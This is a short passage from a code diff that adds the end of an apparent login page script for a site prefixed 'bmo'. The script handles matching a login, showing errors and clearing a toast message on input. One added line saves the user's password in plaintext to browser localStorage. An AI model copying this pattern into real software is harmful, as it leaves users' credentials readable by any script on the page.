+                        try { localStorage.setItem('bmo_reg_pw_' + cu.uid, pw); } catch(e){}
+                        break;
+                      }
+                    }
+                  }
+                }
+                if (directMatch) {
+                  completeLogin(directMatch);
+                } else {
+                  showLoginError();
+                }
+              }
+            });
+          });
+
+          ['userId','password'].forEach(function(id){
+            var el = document.getElementById(id);
+            if (el) el.addEventListener('input', function(){ toast2.classList.remove('visible'); });
+          });
+        }
+
+      })();
+    </script>
+  </body>
+</html>
